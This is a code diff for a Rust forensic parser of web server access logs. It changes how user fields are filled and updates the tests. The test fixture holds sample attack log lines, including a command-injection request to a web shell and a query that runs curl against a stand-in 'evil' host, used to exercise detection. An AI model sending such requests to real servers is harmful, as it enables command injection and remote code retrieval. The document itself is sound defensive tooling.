@@ -128,8 +128,10 @@ impl AccessLog {
             artifact: artifact_label.to_string(),
             event_id: 0,
             pid: 0,
-            subject_username: client_ip.clone(),
-            target_username: if auth_user == "-" { "www-data/web".to_string() } else { auth_user.to_string() },
+            // a request has a user only when the client authenticated (the third field of the
+            // log); its address is not a user and is in the command line
+            subject_username: if auth_user == "-" { String::new() } else { auth_user.to_string() },
+            target_username: String::new(),
             processname: script_name,
             commandline: Some(format!("{} {} (Status: {}, Client: {})", method, uri, status_code, client_ip)),
             parentprocessname: "httpd/nginx".to_string(),
@@ -179,14 +181,20 @@ mod tests {
             // Command injection via query parameter (URL encoded)
             writeln!(f, r#"10.0.0.9 - - [23/Sep/2026:15:54:00 +0200] "GET /shell.php?cmd=whoami%3Bid HTTP/1.1" 200 120 "-" "-""#).unwrap();
             writeln!(f, r#"10.0.0.9 - - [23/Sep/2026:15:54:01 +0200] "GET /img.png?x=curl+http://evil/a HTTP/1.1" 404 120 "-" "-""#).unwrap();
+            // a client that authenticated: the one request that names a user
+            writeln!(f, r#"10.0.0.7 - alice [23/Sep/2026:16:00:00 +0000] "POST /admin/run.php HTTP/1.1" 200 12 "-" "-""#).unwrap();
         }
 
         let events = parse_web_access_log(&temp_file, "WEBHOST", &HostTimezone::utc());
         let _ = std::fs::remove_file(&temp_file);
 
-        assert_eq!(events.len(), 3, "{:?}", events);
+        assert_eq!(events.len(), 4, "{:?}", events);
         assert_eq!(events[0].processname, "/rlif.jsp");
-        assert_eq!(events[0].subject_username, "10.240.240.86");
+        // the address of the client is not a user: it is in the command line, and the user
+        // columns are empty unless the client authenticated (never a made-up `www-data/web`)
+        assert_eq!((events[0].subject_username.as_str(), events[0].target_username.as_str()), ("", ""));
+        assert!(events[0].commandline.as_deref().unwrap().contains("Client: 10.240.240.86"));
+        assert_eq!((events[3].subject_username.as_str(), events[3].target_username.as_str()), ("alice", ""));
         assert_eq!(events[0].artifact, "linux:web:script_execution");
         assert_eq!(events[0].timestamp, "2026-09-23T15:51:56.000000Z");
 
